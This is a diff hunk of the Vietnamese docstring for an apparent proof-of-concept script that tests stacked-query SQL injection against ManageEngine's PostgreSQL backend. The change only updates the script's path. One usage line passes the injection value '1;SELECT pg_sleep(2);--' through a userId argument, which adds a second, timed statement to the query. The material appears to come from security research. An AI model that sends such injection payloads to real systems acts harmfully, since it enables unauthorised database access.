@@ -7,8 +7,8 @@ Thu gui mot payload stacked-query don gian. Neu userId=1; thi cau SELECT goc
 ket thuc som va cau lenh rong phia sau van duoc gui toi PostgreSQL.
 
 Chay tu repo root:
-    python ManageEngine/poc/me_basic_poc.py
-    python ManageEngine/poc/me_basic_poc.py --userId "1;SELECT pg_sleep(2);--"
+    python ManageEngine/linux/poc/me_basic_poc.py
+    python ManageEngine/linux/poc/me_basic_poc.py --userId "1;SELECT pg_sleep(2);--"
 """
 
 import argparse
